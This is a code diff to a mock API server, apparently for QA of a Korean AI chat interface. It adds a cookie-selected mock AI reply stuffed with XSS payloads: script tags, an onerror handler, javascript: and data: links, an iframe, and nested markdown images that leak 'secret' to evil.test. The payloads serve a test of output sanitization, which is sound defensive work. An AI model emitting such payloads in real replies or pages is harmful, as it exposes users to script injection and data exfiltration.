@@ -352,6 +352,31 @@ const AI_REPLY = `이번 달 일정을 정리했습니다.
 
 > 컨텍스트에 없는 일정은 알려 드릴 수 없습니다.`;
 
+// mock_ai_reply=html: raw HTML, dangerous link schemes and image syntax (including the nested bypass) mixed into markdown
+const AI_REPLY_HTML = `HTML 이 섞인 답변입니다.
+
+<script>window.__qaPwned = 1</script>
+
+<img src=x onerror="window.__qaPwned = 2">
+
+<iframe src="https://evil.test/frame"></iframe>
+
+<a href="javascript:window.__qaPwned=4">a 태그 링크</a>
+
+[자바스크립트 링크](javascript:window.__qaPwned=3)
+
+[데이터 링크](data:text/html;base64,PHNjcmlwdD5hbGVydCgxKTwvc2NyaXB0Pg==)
+
+![유출 이미지](https://evil.test/leak?d=secret)
+
+![![](x)중첩 이미지](https://evil.test/nested?d=secret)
+
+!![![](a)이중 중첩](https://evil.test/double?d=secret)
+
+**굵게** 와 <u>밑줄</u> 과 <kbd>Ctrl</kbd>
+
+HTML 답변 끝`;
+
 const AI_PROVIDERS = [
   { provider: "anthropic", status: "active", displayName: "Anthropic" },
   { provider: "codex", status: "active", displayName: "Codex (ChatGPT 계정)" },
@@ -501,6 +526,7 @@ const server = Bun.serve({
     const scope = cookies.mock_scope ?? "default";
     const session = cookies.mock_session ?? null;
     const failTargets = parseList(cookies.mock_fail);
+    const unauthTargets = parseList(cookies.mock_unauth);
     const emptyTargets = parseList(cookies.mock_empty);
     const delayTargets = parseList(cookies.mock_delay_on);
     const delay = Number(cookies.mock_delay ?? 0);
@@ -610,6 +636,8 @@ const server = Bun.serve({
       await sleep(delay);
     if (failTargets.includes(name) && name !== "ai-stream")
       return error(500, "MOCK_FAIL", `mock failure: ${name}`);
+    if (unauthTargets.includes(name) && name !== "session")
+      return error(401, "UNAUTHORIZED", "mock unauthorized");
 
     if (path === "/api/auth/get-session") {
       if (session !== "user") return respond(null);
@@ -853,7 +881,8 @@ const server = Bun.serve({
         );
       const isMidFail = failTargets.includes("ai-stream-mid");
       const encoder = new TextEncoder();
-      const chunks = AI_REPLY.match(/[\s\S]{1,24}/g) ?? [];
+      const reply = cookies.mock_ai_reply === "html" ? AI_REPLY_HTML : AI_REPLY;
+      const chunks = reply.match(/[\s\S]{1,24}/g) ?? [];
       const chunkDelay = Number(cookies.mock_stream_delay ?? 12);
       const stream = new ReadableStream({
         start: async (controller) => {
